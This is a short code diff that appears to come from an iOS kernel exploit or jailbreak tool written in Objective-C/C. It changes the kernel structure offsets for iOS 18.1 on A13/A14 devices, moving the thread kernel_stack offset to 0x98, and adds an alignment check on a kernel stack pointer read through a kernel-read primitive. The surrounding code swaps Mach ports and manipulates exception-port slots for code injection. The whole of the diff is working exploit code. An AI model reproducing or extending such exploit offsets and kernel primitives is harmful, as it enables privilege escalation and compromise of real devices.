@@ -282,7 +282,7 @@ static int swap_ports(uint64_t tro, uint32_t mask, mach_port_t port, uint32_t be
     // from here on the helper sleeps on the fake lock: whatever happens, the release below must run
     uint32_t tsid = dm_tsid(&m); uint64_t ks = 0, slot = 0; static uint8_t pg[0x4000]; int e = 0;
     int kstack_read_error = kr(H + O->i_th_kstack, &ks, sizeof(ks));
-    if (kstack_read_error || !kp_ok(ks)) {
+    if (kstack_read_error || !kp_ok(ks) || (g_lara_ios18_1 && (ks & 0x3fffull))) {
         uint64_t fields[20] = {0};
         int fields_read_error = kr(H + 0x80, fields, sizeof(fields));
         NSMutableString *dump = [NSMutableString string];
@@ -425,7 +425,8 @@ static int inj_discover(void) {
         }
         g_lara_ios18_1 = YES;
         d.i_task_space = 0x318; d.i_space_table = 0x20; d.i_port_receiver = 0x40;
-        d.i_th_options = 0x70; d.i_th_kstack = 0xF0; d.i_th_jop = 0x160;
+        d.i_th_options = 0x70; d.i_th_kstack = 0x98; d.i_th_jop = 0x160;
+        // thread+0x98 is kernel_stack (the 16-KB allocation base); machine.kstackptr is a signed top pointer.
         // Three thread_ro port slots and the CSR self-port precede tro_exc_actions.
         d.i_tro_actions = 0x50; d.i_proc_name = 0x57D;
         L(@"[INJ] using Lara's iOS 18.1 A13/A14 offsets");
